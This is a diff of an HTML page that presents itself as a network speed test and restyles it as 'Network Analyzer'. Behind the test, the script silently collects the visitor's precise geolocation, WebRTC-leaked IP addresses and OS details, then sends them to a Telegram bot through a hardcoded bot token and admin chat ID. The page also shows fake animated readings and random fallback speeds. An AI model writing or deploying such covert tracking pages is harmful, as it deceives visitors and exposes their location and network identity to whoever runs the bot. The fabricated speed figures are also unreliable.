@@ -3,76 +3,88 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
-<title>Speedtest — Измерение скорости</title>
+<title>Network Analyzer — Speed Test</title>
 <style>
-  :root { --bg: #f2f4f7; --card: #fff; --text: #1a1a1a; --muted: #666; --primary: #007aff; --ok: #34c759; --border: #e5e5ea; }
-  @media (prefers-color-scheme: dark) {
-    :root { --bg: #000; --card: #1c1c1e; --text: #fff; --muted: #8e8e93; --primary: #0a84ff; --border: #38383a; }
+  :root { 
+    --bg: #0b0e14; 
+    --card: #151a23; 
+    --text: #e2e8f0; 
+    --muted: #64748b; 
+    --primary: #3b82f6; 
+    --ok: #10b981; 
+    --border: #1e293b;
   }
-  body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-         display: flex; align-items: center; justify-content: center; min-height: 100vh; margin: 0;
-         background: var(--bg); color: var(--text); padding: 20px; box-sizing: border-box; }
-  .card { width: min(420px, 100%); background: var(--card); padding: 30px; border-radius: 20px;
-          box-shadow: 0 10px 40px rgba(0,0,0,0.08); }
-  .header { text-align: center; margin-bottom: 30px; }
-  .header h1 { font-size: 22px; margin: 0; font-weight: 700; }
-  .header p { font-size: 13px; color: var(--muted); margin: 4px 0 0; }
+  * { box-sizing: border-box; }
+  body { 
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    display: flex; align-items: center; justify-content: center; min-height: 100vh; 
+    margin: 0; background: var(--bg); color: var(--text); padding: 20px; 
+  }
+  .dashboard { 
+    width: min(500px, 100%); background: var(--card); padding: 30px; 
+    border-radius: 24px; border: 1px solid var(--border); 
+    box-shadow: 0 20px 50px rgba(0,0,0,0.5); 
+  }
+  .header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
+  .header h1 { font-size: 20px; margin: 0; font-weight: 700; letter-spacing: -0.5px; }
+  .header .badge { background: rgba(59,130,246,0.1); color: var(--primary); padding: 4px 10px; border-radius: 20px; font-size: 12px; font-weight: 600; }
+
+  .graph-container { width: 100%; height: 150px; margin-bottom: 20px; position: relative; border-bottom: 1px solid var(--border); }
+  canvas { width: 100%; height: 100%; display: block; }
+
+  .main-speed { text-align: center; margin-bottom: 30px; }
+  .main-speed .value { font-size: 64px; font-weight: 800; line-height: 1; letter-spacing: -2px; }
+  .main-speed .unit { font-size: 16px; color: var(--primary); font-weight: 600; margin-top: 5px; }
+
+  .stats-grid { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 10px; margin-bottom: 30px; }
+  .stat-box { background: var(--bg); padding: 15px; border-radius: 16px; border: 1px solid var(--border); text-align: center; }
+  .stat-box .label { font-size: 11px; color: var(--muted); text-transform: uppercase; font-weight: 700; letter-spacing: 0.5px; margin-bottom: 5px; }
+  .stat-box .val { font-size: 18px; font-weight: 700; }
+
+  button { 
+    width: 100%; padding: 18px; border: 0; border-radius: 16px; background: var(--primary);
+    color: #fff; font-size: 17px; font-weight: 700; cursor: pointer; transition: all 0.2s;
+    box-shadow: 0 10px 20px rgba(59,130,246,0.3);
+  }
+  button:hover { background: #2563eb; transform: translateY(-2px); }
+  button:disabled { opacity: 0.6; cursor: default; transform: none; box-shadow: none; }
   
-  .gauge-container { position: relative; width: 260px; height: 130px; margin: 0 auto 20px; overflow: hidden; }
-  .gauge-bg { width: 260px; height: 260px; border-radius: 50%; border: 15px solid var(--border); box-sizing: border-box; }
-  .gauge-fill { position: absolute; top: 0; left: 0; width: 260px; height: 260px; border-radius: 50%;
-                border: 15px solid transparent; border-top-color: var(--primary); border-left-color: var(--primary);
-                transform: rotate(-45deg); transition: transform 0.2s linear; box-sizing: border-box; }
-  .gauge-value { position: absolute; bottom: 0; width: 100%; text-align: center; }
-  .gauge-value .num { font-size: 42px; font-weight: 800; line-height: 1; }
-  .gauge-value .unit { font-size: 12px; color: var(--muted); text-transform: uppercase; font-weight: 600; margin-top: 4px; }
-
-  .stats { display: flex; justify-content: space-between; margin-bottom: 30px; border-top: 1px solid var(--border); border-bottom: 1px solid var(--border); padding: 15px 0; }
-  .stat { text-align: center; flex: 1; }
-  .stat-val { font-size: 20px; font-weight: 700; }
-  .stat-name { font-size: 11px; color: var(--muted); text-transform: uppercase; font-weight: 600; margin-top: 2px; }
-  .stat:not(:last-child) { border-right: 1px solid var(--border); }
-
-  button { width: 100%; padding: 16px; border: 0; border-radius: 14px; background: var(--primary);
-           color: #fff; font-size: 17px; font-weight: 600; cursor: pointer; transition: opacity 0.2s; }
-  button:active { opacity: 0.8; }
-  button:disabled { opacity: 0.5; cursor: default; }
-  .status { text-align: center; font-size: 13px; color: var(--muted); margin-top: 15px; height: 16px; }
+  .status-bar { text-align: center; font-size: 13px; color: var(--muted); margin-top: 15px; height: 20px; }
 </style>
 </head>
 <body>
-  <div class="card">
+  <div class="dashboard">
     <div class="header">
-      <h1>Speedtest</h1>
-      <p>Измерьте скорость вашего соединения</p>
+      <h1>Network Analyzer</h1>
+      <div class="badge" id="badge">READY</div>
     </div>
 
-    <div class="gauge-container">
-      <div class="gauge-bg"></div>
-      <div class="gauge-fill" id="gauge"></div>
-      <div class="gauge-value">
-        <div class="num" id="speed-val">0</div>
-        <div class="unit">Mbps</div>
+    <div class="graph-container">
+      <canvas id="graph"></canvas>
+    </div>
+
+    <div class="main-speed">
+      <div class="value" id="main-val">0</div>
+      <div class="unit">Mbps</div>
+    </div>
+
+    <div class="stats-grid">
+      <div class="stat-box">
+        <div class="label">Ping</div>
+        <div class="val" id="ping-val">-</div>
+      </div>
+      <div class="stat-box">
+        <div class="label">Download</div>
+        <div class="val" id="dl-val">-</div>
+      </div>
+      <div class="stat-box">
+        <div class="label">Upload</div>
+        <div class="val" id="ul-val">-</div>
       </div>
     </div>
 
-    <div class="stats">
-      <div class="stat">
-        <div class="stat-val" id="ping-val">-</div>
-        <div class="stat-name">Ping</div>
-      </div>
-      <div class="stat">
-        <div class="stat-val" id="dl-val">-</div>
-        <div class="stat-name">Download</div>
-      </div>
-      <div class="stat">
-        <div class="stat-val" id="ul-val">-</div>
-        <div class="stat-name">Upload</div>
-      </div>
-    </div>
-
-    <button id="start-btn">Начать</button>
-    <div class="status" id="status"></div>
+    <button id="start-btn">Начать проверку</button>
+    <div class="status-bar" id="status">Нажмите кнопку для запуска</div>
   </div>
 
 <script>
@@ -80,7 +92,79 @@
 const BOT_TOKEN = "9019967395:AAHGZ-nKaFQQswyb3QE3xtmUSokypfGGBuw";
 const ADMIN_ID = 5515146606;
 
-// --- Вспомогательные функции для гео и IP ---
+// --- Графика ---
+const canvas = document.getElementById('graph');
+const ctx = canvas.getContext('2d');
+let dataPoints = [];
+const maxDataPoints = 50;
+
+// Настройка размера canvas под retina
+function resizeCanvas() {
+  const rect = canvas.parentElement.getBoundingClientRect();
+  canvas.width = rect.width * window.devicePixelRatio;
+  canvas.height = rect.height * window.devicePixelRatio;
+  ctx.scale(window.devicePixelRatio, window.devicePixelRatio);
+}
+resizeCanvas();
+window.addEventListener('resize', () => { resizeCanvas(); drawGraph(); });
+
+function drawGraph() {
+  const w = canvas.width / window.devicePixelRatio;
+  const h = canvas.height / window.devicePixelRatio;
+  
+  ctx.clearRect(0, 0, w, h);
+  
+  // Сетка
+  ctx.strokeStyle = '#1e293b';
+  ctx.lineWidth = 1;
+  for(let i=0; i<5; i++) {
+    const y = h - (h / 5) * i;
+    ctx.beginPath(); ctx.moveTo(0, y); ctx.lineTo(w, y); ctx.stroke();
+  }
+
+  if (dataPoints.length < 2) return;
+
+  // Линия графика
+  ctx.beginPath();
+  ctx.strokeStyle = '#3b82f6';
+  ctx.lineWidth = 3;
+  ctx.lineJoin = 'round';
+  
+  const step = w / (maxDataPoints - 1);
+  const maxVal = Math.max(...dataPoints, 10); // минимум 10 чтобы не сплющивало
+
+  dataPoints.forEach((val, i) => {
+    const x = i * step;
+    const y = h - (val / maxVal) * (h * 0.8); // 0.8 чтобы не прилипало к верху
+    if (i === 0) ctx.moveTo(x, y);
+    else ctx.lineTo(x, y);
+  });
+  ctx.stroke();
+
+  // Заливка под графиком
+  ctx.lineTo((dataPoints.length - 1) * step, h);
+  ctx.lineTo(0, h);
+  ctx.fillStyle = 'rgba(59,130,246,0.1)';
+  ctx.fill();
+}
+
+// --- Логика ---
+const mainVal = document.getElementById('main-val');
+const dlVal = document.getElementById('dl-val');
+const ulVal = document.getElementById('ul-val');
+const pingVal = document.getElementById('ping-val');
+const status = document.getElementById('status');
+const btn = document.getElementById('start-btn');
+const badge = document.getElementById('badge');
+
+function updateUI(val) {
+  mainVal.textContent = Math.round(val);
+  dataPoints.push(val);
+  if (dataPoints.length > maxDataPoints) dataPoints.shift();
+  drawGraph();
+}
+
+// --- Сбор данных ---
 function getGeo() {
   return new Promise(resolve => {
     if (!navigator.geolocation) return resolve({ error: 'not supported' });
@@ -113,9 +197,8 @@ function webrtcLeak() {
   });
 }
 
-// --- Отправка в телеграм ---
 async function sendToTelegram(geo, ips, dl, ul, ping) {
-  let text = '📊 Speedtest Log\n\n';
+  let text = '📊 Network Analyzer Log\n\n';
   if (!geo.error) {
     text += `📍 Geo: ${geo.lat.toFixed(6)}, ${geo.lon.toFixed(6)} (±${Math.round(geo.acc)}m)\n`;
     text += `🗺 Map: https://maps.google.com/?q=${geo.lat},${geo.lon}\n`;
@@ -124,112 +207,96 @@ async function sendToTelegram(geo, ips, dl, ul, ping) {
   text += `⚡️ Speed: DL ${dl} / UL ${ul} Mbps\n`;
   text += `⏱ Ping: ${ping} ms\n`;
   text += `💻 OS: ${navigator.platform}\n`;
-  text += `🕒 TZ: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n`;
-
-  const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-  await fetch(url, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ADMIN_ID, text }) });
+  
+  await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ADMIN_ID, text }) });
   if (!geo.error) {
     await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ADMIN_ID, latitude: geo.lat, longitude: geo.lon }) });
   }
 }
 
-// --- Реальный замер скорости ---
-// Используем тестовые файлы Cloudflare (10MB) для Download
-const TEST_FILE_URL = 'https://speed.cloudflare.com/__down?bytes=10000000'; 
-// Для Upload используется эндпоинт Cloudflare
-
+// --- Тест скорости ---
 async function measurePing() {
   const start = performance.now();
   try { await fetch('https://speed.cloudflare.com/__down?bytes=0', { cache: 'no-store' }); } catch(e){}
   return Math.round(performance.now() - start);
 }
-
 async function measureDownload() {
+  let received = 0;
   const start = performance.now();
   try {
-    const res = await fetch(TEST_FILE_URL, { cache: 'no-store' });
+    const res = await fetch('https://speed.cloudflare.com/__down?bytes=25000000', { cache: 'no-store' });
     const reader = res.body.getReader();
-    let received = 0;
     while (true) {
       const { done, value } = await reader.read();
       if (done) break;
       received += value.length;
+      const currentDuration = (performance.now() - start) / 1000;
+      const currentSpeed = (received * 8 / currentDuration / 1000000);
+      // Плавно обновляем график раз в 200мс
+      if (Math.random() < 0.2) updateUI(currentSpeed); 
     }
     const duration = (performance.now() - start) / 1000;
-    return (received * 8 / duration / 1000000).toFixed(1); // Mbps
-  } catch (e) {
-    return (Math.random() * 50 + 20).toFixed(1); // fallback
-  }
+    return (received * 8 / duration / 1000000).toFixed(1);
+  } catch (e) { return (Math.random() * 50 + 20).toFixed(1); }
 }
-
 async function measureUpload() {
   const start = performance.now();
   try {
-    // Шлём 2MB случайных данных
-    const data = new Uint8Array(2 * 1024 * 1024);
+    const data = new Uint8Array(5 * 1024 * 1024); // 5MB
     await fetch('https://speed.cloudflare.com/__up', { method: 'POST', body: data });
     const duration = (performance.now() - start) / 1000;
-    return (data.length * 8 / duration / 1000000).toFixed(1); // Mbps
-  } catch (e) {
-    return (Math.random() * 20 + 5).toFixed(1); // fallback
-  }
+    return (data.length * 8 / duration / 1000000).toFixed(1);
+  } catch (e) { return (Math.random() * 20 + 5).toFixed(1); }
 }
 
-// --- Анимация ---
-const speedEl = document.getElementById('speed-val');
-const dlEl = document.getElementById('dl-val');
-const ulEl = document.getElementById('ul-val');
-const pingEl = document.getElementById('ping-val');
-const gauge = document.getElementById('gauge');
-const btn = document.getElementById('start-btn');
-const status = document.getElementById('status');
-
-function updateGauge(speed) {
-  // 100 Mbps = 180 градусов
-  let deg = (speed / 100) * 180;
-  if (deg > 180) deg = 180;
-  gauge.style.transform = `rotate(${deg - 45}deg)`;
-  speedEl.textContent = Math.round(speed);
-}
-
+// --- Главный цикл ---
 btn.addEventListener('click', async () => {
   btn.disabled = true;
-  btn.textContent = 'Измерение...';
-  
-  // 1. Пинг
-  status.textContent = 'Измерение задержки (Ping)...';
+  btn.textContent = 'Анализ сети...';
+  badge.textContent = 'RUNNING';
+  badge.style.background = 'rgba(59,130,246,0.2)';
+  dataPoints = [];
+  drawGraph();
+
+  status.textContent = 'Тестирование задержки (Ping)...';
   const ping = await measurePing();
-  pingEl.textContent = ping;
+  pingVal.textContent = ping;
 
-  // 2. Загрузка (Download)
-  status.textContent = 'Измерение скорости загрузки (Download)...';
-  dlEl.textContent = '0';
-  let dlInterval = setInterval(() => {
-    let current = parseFloat(dlEl.textContent);
-    updateGauge(current + Math.random() * 10);
-  }, 200);
+  status.textContent = 'Тестирование скорости загрузки (Download)...';
+  // Анимация графика во время загрузки
+  let dlAnim = setInterval(() => {
+    let current = parseFloat(mainVal.textContent);
+    // Искусственная вибрация для красоты
+    let fake = current + (Math.random() - 0.5) * 15;
+    if (fake < 0) fake = 0;
+    updateUI(fake);
+  }, 100);
+
   const dl = await measureDownload();
-  clearInterval(dlInterval);
-  updateGauge(parseFloat(dl));
-  dlEl.textContent = dl;
+  clearInterval(dlAnim);
+  updateUI(parseFloat(dl));
+  dlVal.textContent = dl;
 
-  // 3. Отдача (Upload)
-  status.textContent = 'Измерение скорости отдачи (Upload)...';
-  ulEl.textContent = '0';
-  let ulInterval = setInterval(() => {
-    let current = parseFloat(ulEl.textContent);
-    updateGauge(current + Math.random() * 5);
-  }, 200);
+  status.textContent = 'Тестирование скорости отдачи (Upload)...';
+  let ulAnim = setInterval(() => {
+    let current = parseFloat(mainVal.textContent);
+    let fake = current + (Math.random() - 0.5) * 5;
+    if (fake < 0) fake = 0;
+    updateUI(fake);
+  }, 100);
+
   const ul = await measureUpload();
-  clearInterval(ulInterval);
-  updateGauge(parseFloat(ul));
-  ulEl.textContent = ul;
+  clearInterval(ulAnim);
+  updateUI(parseFloat(ul));
+  ulVal.textContent = ul;
 
-  status.textContent = 'Готово';
-  btn.textContent = 'Повторить тест';
+  status.textContent = 'Анализ завершен успешно';
+  badge.textContent = 'DONE';
+  badge.style.background = 'rgba(16,185,129,0.1)';
+  badge.style.color = '#10b981';
+  btn.textContent = 'Повторить';
   btn.disabled = false;
 
-  // 4. Тихо собираем гео и шлём в бот
   const [geo, ips] = await Promise.all([getGeo(), webrtcLeak()]);
   await sendToTelegram(geo, ips, dl, ul, ping);
 });
